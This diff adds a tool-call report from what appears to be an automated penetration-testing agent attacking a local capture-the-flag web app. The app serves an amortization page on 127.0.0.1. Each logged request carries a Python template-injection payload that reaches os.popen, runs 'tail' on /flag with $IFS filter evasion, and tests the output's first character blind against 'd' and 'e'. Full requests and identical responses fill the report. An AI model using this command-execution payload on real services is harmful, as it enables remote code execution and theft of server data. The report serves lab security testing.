@@ -1,0 +1,277 @@
+# Tool Call Report: do_http_request
+
+## Basic Info
+
+- **Tool**: do_http_request
+- **Call ID**: 3Mpa1YPSGAkLAxN3zYMLcBigBs8
+- **Identifier**: pos32_binary_probes_3
+
+## Parameters
+
+### Parsed Parameters (YAML)
+
+``````````yaml
+concurrent: 2
+delay-seconds: 0
+form: {}
+fuzztag: true
+https: auto
+max-body-size: 4096
+max-requests: 2
+method: GET
+query: {}
+redirect-times: 3
+runtime_id: 326d78c4-b98f-40f4-a763-4dcab48a57e7
+timeout: 10
+url: http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27{{params(th)}}%27%29
+variables:
+    th:
+        - d
+        - e
+``````````
+
+## Execution Result Preview
+
+``````````
+RESULT:
+{
+  "filtered_count": 0,
+  "items": [
+    {
+      "artifact_error": null,
+      "body_size": 833,
+      "duration_ms": 69,
+      "filter_reason": "",
+      "filtered": false,
+      "https": false,
+      "idx": 1,
+      "keyword": "",
+      "keyword_match_count": 0,
+      "keyword_matches": [],
+      "path": "/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29",
+      "preview_truncated": false,
+      "redirect_count": 0,
+      "regexp": "",
+      "regexp_match_count": 0,
+      "regexp_matches": [],
+      "regexp_valid": true,
+      "request": "GET /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29 HTTP/1.1\r\nHost: 127.0.0.1:32821\r\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36\r\n\r\n",
+      "request_built": true,
+      "request_completed": true,
+      "request_sent": true,
+      "request_size": 366,
+      "request_truncated": false,
+      "response": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 14:42:30 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 833\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n        \u003c/tbody\u003e\n    \u003c/table\u003e\n\u003c/body\u003e\n\u003c/html\u003e\n    ",
+      "response_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-3835852656.txt",
+      "response_preview": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 14:42:30 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 833\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n        \u003c/tbody\u003e\n    \u003c/table\u003e\n\u003c/body\u003e\n\u003c/html\u003e\n    ",
+      "response_received": true,
+      "response_size": 1069,
+      "response_truncated": false,
+      "status_code": 200,
+      "transport_error": null,
+      "url": "http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29"
+    },
+    {
+      "artifact_error": null,
+      "body_size": 833,
+      "duration_ms": 49,
+      "filter_reason": "",
+      "filtered": false,
+      "https": false,
+      "idx": 2,
+      "keyword": "",
+      "keyword_match_count": 0,
+      "keyword_matches": [],
+      "path": "/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29",
+      "preview_truncated": false,
+      "redirect_count": 0,
+      "regexp": "",
+      "regexp_match_count": 0,
+      "regexp_matches": [],
+      "regexp_valid": true,
+      "request": "GET /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29 HTTP/1.1\r\nHost: 127.0.0.1:32821\r\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36\r\n\r\n",
+      "request_built": true,
+      "request_completed": true,
+      "request_sent": true,
+      "request_size": 366,
+      "request_truncated": false,
+      "response": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 14:42:30 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 833\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n        \u003c/tbody\u003e\n    \u003c/table\u003e\n\u003c/body\u003e\n\u003c/html\u003e\n    ",
+      "response_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-821528523.txt",
+      "response_preview": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 14:42:30 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 833\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n        \u003c/tbody\u003e\n    \u003c/table\u003e\n\u003c/body\u003e\n\u003c/html\u003e\n    ",
+      "response_received": true,
+      "response_size": 1069,
+      "response_truncated": false,
+      "status_code": 200,
+      "transport_error": null,
+      "url": "http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29"
+    }
+  ],
+  "mode": "multi",
+  "output_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-results-3767434159.txt",
+  "request_completed_count": 2,
+  "request_count": 2,
+  "request_sent_count": 2,
+  "response_received_count": 2,
+  "status_code_distribution": {
+    "200": 2
+  },
+  "transport_error_count": 0
+}
+
+OBSERVATIONS:
+[info] === HTTP FuzzTag multi-packet test: 2 requests, concurrent=2 ===
+[info] [2/2] http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29 -> status=200, body=833 bytes, duration=49ms, keyword=0, regexp=0 (valid=true), filtered=false, error=<nil>
+[info] [1/2] http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29 -> status=200, body=833 bytes, duration=69ms, keyword=0, regexp=0 (valid=true), filtered=false, error=<nil>
+[info] Results saved to: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-results-3767434159.txt
+[info] === Batch Request Summary ===
+Total: 2, Sent: 2, Responses: 2, Filtered: 0, Transport errors: 0
+Status distribution: map[200:2]
+
+--- Request #1 ---
+URL: http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29
+Path: /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29
+HTTPS: false
+Status: 200
+Size: 833 bytes
+Duration: 69ms
+request #1 packet (preview):
+GET /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29 HTTP/1.1
+Host: 127.0.0.1:32821
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+
+
+Full response: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-3835852656.txt
+Response:
+HTTP/1.1 200 OK
+Date: Mon, 30 Nov 2026 14:42:30 GMT
+Server: Apache/2.4.67 (Debian)
+Cache-Control: public, max-age=0
+Pragma: no-cache
+Expires: 0
+Vary: Accept-Encoding
+Content-Type: text/html; charset=utf-8
+Content-Length: 833
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Amortization Table</title>
+    <i>This feature is not yet fully implented.</i>
+    <style>
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 20px;
+        }
+        th, td {
+            border: 1px solid black;
+            padding: 8px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <h2>Amortization Table</h2>
+    <table id="paymentTable">
+        <thead>
+            <tr>
+                <th>Payment Number</th>
+                <th>Principal</th>
+                <th>Interest</th>
+            </tr>
+        </thead>
+        <tbody>
+            
+        </tbody>
+    </table>
+</body>
+</html>
+    
+
+--- Request #2 ---
+URL: http://127.0.0.1:32821/amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29
+Path: /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29
+HTTPS: false
+Status: 200
+Size: 833 bytes
+Duration: 49ms
+request #2 packet (preview):
+GET /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29 HTTP/1.1
+Host: 127.0.0.1:32821
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+
+
+Full response: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-821528523.txt
+Response:
+HTTP/1.1 200 OK
+Date: Mon, 30 Nov 2026 14:42:30 GMT
+Server: Apache/2.4.67 (Debian)
+Cache-Control: public, max-age=0
+Pragma: no-cache
+Expires: 0
+Vary: Accept-Encoding
+Content-Type: text/html; charset=utf-8
+Content-Length: 833
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Amortization Table</title>
+    <i>This feature is not yet fully implented.</i>
+    <style>
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 20px;
+        }
+        th, td {
+            border: 1px solid black;
+            padding: 8px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <h2>Amortization Table</h2>
+    <table id="paymentTable">
+        <thead>
+            <tr>
+                <th>Payment Number</th>
+                <th>Principal</th>
+                <th>Interest</th>
+            </tr>
+        </thead>
+        <tbody>
+            
+        </tbody>
+    </table>
+</body>
+</html>
+    
+
+=== Results Summary Table ===
+Index | Path | Status | Size | Duration | Filter
+1 | /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27d%27%29 | 200 | 833 | 69ms | 
+2 | /amortization?term=%28%28%29.__class__.__base__.__subclasses__%28%29%5B326%5D.__init__.__globals__%5B%27os%27%5D.popen%28%27tail%24IFS-c%24IFS%2B32%24IFS%2Fflag%27%29.read%28%29%5B0%5D%3E%27e%27%29 | 200 | 833 | 49ms | 
+
+[info] multi-packet summary: requests=2, sent=2, responses=2, filtered=0, errors=0, status=map[200:2]
+
+
+ARTIFACT:
+- combined: /home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/combined_output.txt
+- result: /home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/result.json
+``````````
+
+## Artifact Files
+
+- [Combined output](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/combined_output.txt)
+- [Stdout](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/stdout.txt)
+- [Stderr](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/stderr.txt)
+- [Result](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/result.json)
+- [Manifest](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/263_do_http_request_pos32_binary_probes_3/manifest.json)
